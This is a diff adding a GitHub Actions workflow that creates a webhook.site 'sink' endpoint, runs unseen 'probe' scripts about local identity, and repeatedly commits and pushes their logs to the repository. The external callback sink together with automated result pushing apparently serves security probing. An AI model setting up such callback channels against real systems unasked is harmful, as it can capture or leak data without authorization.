@@ -1,0 +1,44 @@
+name: i25279-probe2-local-identity
+on:
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  probe2:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: '3.12'
+      - name: deps
+        run: pip install -q cryptography websocket-client requests
+      - name: make sink
+        run: |
+          mkdir -p i25279_out2
+          curl -sS -m 30 -X POST -H 'Content-Type: application/json' -d '{"default_status":200,"default_content":"ok","default_content_type":"text/plain"}' https://webhook.site/token > i25279_out2/sink2.json
+          echo "SINK_UUID=$(jq -r .uuid i25279_out2/sink2.json)" >> "$GITHUB_ENV"
+          git config user.name artex
+          git config user.email artex@local
+          git add i25279_out2/sink2.json
+          git commit -m "i25279 probe2 sink" || true
+          git pull --rebase origin main || true
+          git push || true
+      - name: probe2
+        run: |
+          git config user.name artex
+          git config user.email artex@local
+          (while true; do sleep 25; git add i25279_out2 >/dev/null 2>&1 || true; git commit -m "i25279 probe2 partial" >/dev/null 2>&1 || true; git pull --rebase origin main >/dev/null 2>&1 || true; git push >/dev/null 2>&1 || true; done) &
+          echo $! > .p2_loop_pid
+          OUTDIR=i25279_out2 python3 i25279/i25279_probe2.py 2>&1 | tee i25279_out2/probe2_log.txt
+          kill $(cat .p2_loop_pid) 2>/dev/null || true
+          OUTDIR=i25279_out2 python3 i25279/i25279_candidates.py 2>&1 | tee i25279_out2/candidates_log.txt
+      - name: commit
+        if: always()
+        run: |
+          git config user.name artex
+          git config user.email artex@local
+          git add i25279_out2 || true
+          git commit -m "i25279 probe2 full" || true
+          for i in 1 2 3 4 5 6; do git pull --rebase origin main || true; git push && break; sleep 6; done
